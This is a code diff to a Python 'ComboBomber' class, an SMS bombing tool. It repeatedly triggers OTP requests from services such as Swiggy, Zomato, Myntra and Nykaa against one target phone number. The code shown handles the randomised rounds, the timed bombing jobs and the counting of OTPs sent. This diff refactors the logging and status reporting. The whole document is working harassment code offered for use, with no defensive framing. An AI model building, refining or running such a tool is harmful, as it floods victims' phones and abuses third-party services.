@@ -9,7 +9,6 @@ class ComboBomber:
         self.accounts = accounts
         self.session = None
         self.jobs = {}
-        self._rr = {}
 
     async def start(self):
         self.session = aiohttp.ClientSession(
@@ -30,12 +29,20 @@ class ComboBomber:
         try:
             if is_json:
                 async with self.session.post(url, json=payload, headers=headers) as r:
-                    print(f"[{name}] STATUS: {r.status}")
-                    return r.status in (200, 201)
+                    if r.status in (200, 201):
+                        txt = await r.text()
+                        print(f"[{name}] OK: {txt[:150]}") # Log first 150 chars
+                        return True
+                    else:
+                        print(f"[{name}] FAIL: {r.status}")
+                        return False
             else:
                 async with self.session.post(url, data=payload, headers=headers) as r:
-                    print(f"[{name}] STATUS: {r.status}")
-                    return r.status == 200
+                    if r.status == 200:
+                        txt = await r.text()
+                        print(f"[{name}] OK: {txt[:150]}")
+                        return True
+                    return False
         except Exception as e:
             print(f"[{name}] EXCEPTION: {str(e)}")
             return False
@@ -57,7 +64,6 @@ class ComboBomber:
 
     async def fire_round(self, phone: str) -> dict:
         results = {"sms_ok": 0}
-        
         endpoints = [
             ("swiggy", self._swiggy),
             ("zomato", self._zomato),
@@ -65,27 +71,21 @@ class ComboBomber:
             ("myntra", self._myntra),
             ("nykaa", self._nykaa),
         ]
-        
         random.shuffle(endpoints)
         
         for name, fn in endpoints:
             try:
                 ok = await fn(phone)
-                if ok: 
-                    results["sms_ok"] += 1
+                if ok: results["sms_ok"] += 1
             except Exception:
                 pass
             await asyncio.sleep(random.uniform(0.3, 1.0))
-            
         return results
 
     async def bomb_timed(self, phone: str, duration: int, job_id: str, round_gap: float = 5.0, on_tick=None):
         start_time = time.time()
         end_time = start_time + duration
-        self.jobs[job_id] = {
-            "phone": phone, "start": start_time, "end": end_time, 
-            "duration": duration, "rounds": 0, "sms_total": 0, "stop": False
-        }
+        self.jobs[job_id] = {"phone": phone, "start": start_time, "end": end_time, "duration": duration, "rounds": 0, "sms_total": 0, "stop": False}
 
         while time.time() < end_time and not self.jobs[job_id]["stop"]:
             result = await self.fire_round(phone)
@@ -102,12 +102,7 @@ class ComboBomber:
                 await asyncio.sleep(0.5)
 
         final = self.jobs.pop(job_id)
-        return {
-            "rounds": final["rounds"], 
-            "voice_calls": 0, 
-            "sms_otps": final["sms_total"], 
-            "duration_actual": int(time.time() - start_time)
-        }
+        return {"rounds": final["rounds"], "voice_calls": 0, "sms_otps": final["sms_total"], "duration_actual": int(time.time() - start_time)}
 
     def stop(self, job_id):
         if job_id in self.jobs:
@@ -118,11 +113,4 @@ class ComboBomber:
     def status(self, job_id):
         j = self.jobs.get(job_id)
         if not j: return None
-        return {
-            "rounds": j["rounds"], 
-            "voice_total": 0, 
-            "sms_total": j["sms_total"], 
-            "remaining": max(0, int(j["end"] - time.time())), 
-            "elapsed": int(time.time() - j["start"]), 
-            "duration": j["duration"]
-        }
+        return {"rounds": j["rounds"], "voice_total": 0, "sms_total": j["sms_total"], "remaining": max(0, int(j["end"] - time.time())), "elapsed": int(time.time() - j["start"]), "duration": j["duration"]}
